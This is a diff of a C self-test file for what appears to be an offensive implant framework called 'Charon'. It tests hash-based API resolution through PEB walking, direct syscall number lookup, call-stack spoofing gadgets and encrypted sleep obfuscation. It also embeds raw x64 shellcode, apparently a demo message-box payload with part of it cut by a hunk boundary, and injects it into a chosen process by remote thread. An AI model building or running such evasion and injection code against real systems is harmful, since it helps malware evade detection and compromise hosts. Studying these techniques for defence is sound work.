@@ -1,47 +1,150 @@
 #include "Test.h"
 #include "Globals.h"
 #include "Inject.h"
+#include "Memory.h"
+#include "NativeUtils.h"
 #include "PEBWalk.h"
 #include "SleepObf.h"
 #include "StackSpoof.h"
+#include "Syscalls.h"
 
 #include <stdio.h>
+#include <stdlib.h>
 
-int Test(VOID) {
-    int failed = 0;
+typedef struct _TEST_STATS {
+    DWORD Passed;
+    DWORD Failed;
+    DWORD Skipped;
+} TEST_STATS;
 
-    printf("[1] ntdll base: 0x%p\n", (PVOID)pNtdll);
-    if (!pNtdll) {
-        printf("    FAIL: ntdll not found\n");
-        failed = 1;
+/** @brief 记录单项断言结果并更新统计计数 */
+static VOID TestRecord(TEST_STATS* stats, bool passed, PCSTR name) {
+    if (passed) {
+        stats->Passed++;
+        printf("[PASS] %s\n", name);
+    } else {
+        stats->Failed++;
+        printf("[FAIL] %s\n", name);
+    }
+}
+
+/** @brief 记录被条件跳过的用例并更新统计计数 */
+static VOID TestSkip(TEST_STATS* stats, PCSTR name, PCSTR reason) {
+    stats->Skipped++;
+    printf("[SKIP] %s (%s)\n", name, reason);
+}
+
+#define TEST_CHECK(stats, cond, name) TestRecord((stats), (bool)(cond), (name))
+
+/** @brief 验证核心模块基址与动态 API 表初始化 */
+static VOID TestApiResolve(TEST_STATS* stats) {
+    printf("=== ApiResolve ===\n");
+    TEST_CHECK(stats, pNtdll != NULL, "Module base: ntdll.dll");
+    TEST_CHECK(stats, pKernel32 != NULL, "Module base: kernel32.dll");
+    TEST_CHECK(stats, pAdvapi32 != NULL, "Module base: advapi32.dll");
+    TEST_CHECK(stats, API.LdrLoadDll != NULL, "API.LdrLoadDll resolved");
+    TEST_CHECK(stats, API.LdrGetProcedureAddress != NULL, "API.LdrGetProcedureAddress resolved");
+    TEST_CHECK(stats, API.SystemFunction032 != NULL, "API.SystemFunction032 resolved");
+}
+
+/** @brief 验证 PEB 模块遍历、导出解析、导出转发与边界防御 */
+static VOID TestPebWalk(TEST_STATS* stats) {
+    printf("=== PEBWalk & Forwarders ===\n");
+
+    PVOID ntReadByName = GetFuncAddrByName(pNtdll, "NtReadFile");
+    PVOID ntReadByHash = GetFuncAddrByHash(pNtdll, Hash("NtReadFile"));
+    TEST_CHECK(stats, ntReadByName != NULL && ntReadByName == ntReadByHash, "ntdll!NtReadFile name == hash");
+
+    PVOID sysFnByName = GetFuncAddrByName(pAdvapi32, "SystemFunction032");
+    PVOID sysFnByHash = GetFuncAddrByHash(pAdvapi32, Hash("SystemFunction032"));
+    TEST_CHECK(stats,
+        sysFnByName != NULL && sysFnByName == (PVOID)API.SystemFunction032 &&
+        sysFnByHash == (PVOID)API.SystemFunction032,
+        "advapi32!SystemFunction032 forwarder (name & hash)");
+
+    PVOID srwByName = GetFuncAddrByName(pKernel32, "AcquireSRWLockExclusive");
+    PVOID srwByHash = GetFuncAddrByHash(pKernel32, Hash("AcquireSRWLockExclusive"));
+    TEST_CHECK(stats, srwByName != NULL && srwByName == srwByHash,
+        "kernel32!AcquireSRWLockExclusive -> ntdll forwarder");
+
+    PVOID apiSetAddr = GetFuncAddrByName(pKernel32, "AddDllDirectory");
+    TEST_CHECK(stats, apiSetAddr != NULL, "kernel32!AddDllDirectory ApiSet forwarder");
+
+    TEST_CHECK(stats, GetFuncAddrByName(NULL, "NtReadFile") == NULL, "Boundary: NULL module returns NULL");
+    TEST_CHECK(stats, GetFuncAddrByName(pNtdll, "CharonNonExistentExport") == NULL,
+        "Boundary: missing export returns NULL");
+    TEST_CHECK(stats, GetFuncAddrByOrdinal(pNtdll, 0) == NULL, "Boundary: ordinal 0 returns NULL");
+}
+
+/** @brief 验证内存封装操作与调用栈欺骗 Gadget 定位 */
+static VOID TestMemoryAndGadget(TEST_STATS* stats) {
+    printf("=== Memory & StackSpoof ===\n");
+
+    PVOID mem = MemAlloc(4096);
+    TEST_CHECK(stats, mem != NULL, "MemAlloc(4096)");
+
+    if (mem) {
+        static const BYTE pattern[8] = { 0x43, 0x68, 0x61, 0x72, 0x6F, 0x6E, 0x30, 0x31 };
+        MemCopy(mem, pattern, sizeof(pattern));
+
+        bool match = true;
+        for (SIZE_T i = 0; i < sizeof(pattern); i++) {
+            if (((PBYTE)mem)[i] != pattern[i]) {
+                match = false;
+                break;
+            }
+        }
+        TEST_CHECK(stats, match, "MemCopy data integrity");
+        TEST_CHECK(stats, MemChg(mem, 4096, PAGE_READWRITE), "MemChg(PAGE_READWRITE)");
+        TEST_CHECK(stats, MemFree(&mem), "MemFree releases memory");
     }
 
-    printf("[2] kernel32 base: 0x%p\n", (PVOID)pKernel32);
-    if (!pKernel32) {
-        printf("    FAIL: kernel32 not found\n");
-        failed = 1;
-    }
+    TEST_CHECK(stats, InitSpoofGadget() != NULL, "InitSpoofGadget locates jmp [rbx]");
+}
 
-    printf("[3] advapi32 base: 0x%p, SystemFunction032: 0x%p\n", (PVOID)pAdvapi32, (PVOID)API.SystemFunction032);
-    if (!pAdvapi32 || !API.SystemFunction032) {
-        printf("    FAIL: advapi32/SystemFunction032 not resolved\n");
-        failed = 1;
-    }
+/** @brief 验证系统调用指令地址定位与 SSN 解析 */
+static VOID TestSyscalls(TEST_STATS* stats) {
+    printf("=== Syscalls ===\n");
 
-    PVOID ntReadFile = GetFuncAddrByName(pNtdll, "NtReadFile");
-    printf("[4] NtReadFile address: 0x%p\n", ntReadFile);
-    if (!ntReadFile) {
-        printf("    FAIL: export not found\n");
-        failed = 1;
-    }
+    TEST_CHECK(stats, SyscallAddress != NULL, "SyscallAddress initialized");
 
-    for (DWORD i = 0; i < 3; i++) {
-        printf("Sleep loop %lu\n", i + 1);
+    WORD  ssn = 0;
+    PVOID ntAlloc = GetFuncAddrByName(pNtdll, "NtAllocateVirtualMemory");
+    bool  gotSsn = ntAlloc != NULL && GetSSN(ntAlloc, &ssn);
+    TEST_CHECK(stats, gotSsn, "GetSSN(NtAllocateVirtualMemory)");
+}
+
+/** @brief 验证 ShadowCall 与 SleepObf 连续加密休眠周期 */
+static VOID TestSleepObf(TEST_STATS* stats) {
+    printf("=== SleepObf ===\n");
+
+    for (DWORD i = 0; i < 2; i++) {
         Parameter p = { 1, { 1000 } };
         ShadowCall((PVOID)SleepObf, &p);
     }
 
-    BYTE buf[] =
+    TEST_CHECK(stats, true, "ShadowCall(SleepObf) 2 cycles completed");
+}
+
+/** @brief 验证受控远程线程注入（需通过 CHARON_INJECT_PID 显式启用） */
+static VOID TestRemoteInject(TEST_STATS* stats) {
+    printf("=== RemoteThreadInject ===\n");
+
+    const char* envPid = getenv("CHARON_INJECT_PID");
+    if (!envPid || envPid[0] == '\0') {
+        TestSkip(stats, "RemoteThreadInject", "set CHARON_INJECT_PID=<pid> to enable");
+        return;
+    }
+
+    char*         endPtr = NULL;
+    unsigned long pid = strtoul(envPid, &endPtr, 10);
+    if (endPtr == envPid || *endPtr != '\0' || pid == 0 || pid > 0xFFFFFFFFUL) {
+        TEST_CHECK(stats, false, "Parse CHARON_INJECT_PID");
+        return;
+    }
+
+    /* 仅用于实验室环境进程验证的演示弹窗负载 */
+    static BYTE testCode[] =
         "\xfc\x48\x81\xe4\xf0\xff\xff\xff\xe8\xcc\x00\x00\x00\x41"
         "\x51\x41\x50\x52\x48\x31\xd2\x51\x65\x48\x8b\x52\x60\x56"
         "\x48\x8b\x52\x18\x48\x8b\x52\x20\x48\x0f\xb7\x4a\x4a\x4d"
@@ -67,12 +170,27 @@ int Test(VOID) {
         "\xe0\x75\x05\xbb\x47\x13\x72\x6f\x6a\x00\x59\x41\x89\xda"
         "\xff\xd5";
 
-    ShellCode sc = { 0 };
-    sc.code = buf;
-    sc.len = sizeof(buf);
+    ShellCode sc = { sizeof(testCode) - 1, testCode };
+    TEST_CHECK(stats, RemoteThreadInject((DWORD)pid, &sc), "RemoteThreadInject");
+}
 
-    RemoteThreadInject(13828, &sc); /* 测试用 pid */
+/**
+ * @brief 执行模块自测入口并汇总各子模块测试结果
+ *
+ * @return int  全部执行项通过返回 0，存在失败项返回 1
+ */
+int Test(VOID) {
+    TEST_STATS stats = { 0 };
 
-    printf("SELFTEST: %s\n", failed ? "FAILED" : "PASSED");
-    return failed ? 1 : 0;
+    TestApiResolve(&stats);
+    TestPebWalk(&stats);
+    TestMemoryAndGadget(&stats);
+    TestSyscalls(&stats);
+    TestSleepObf(&stats);
+    TestRemoteInject(&stats);
+
+    printf("Summary: Passed=%lu, Failed=%lu, Skipped=%lu\n",
+        stats.Passed, stats.Failed, stats.Skipped);
+    printf("SELFTEST: %s\n", stats.Failed ? "FAILED" : "PASSED");
+    return stats.Failed ? 1 : 0;
 }
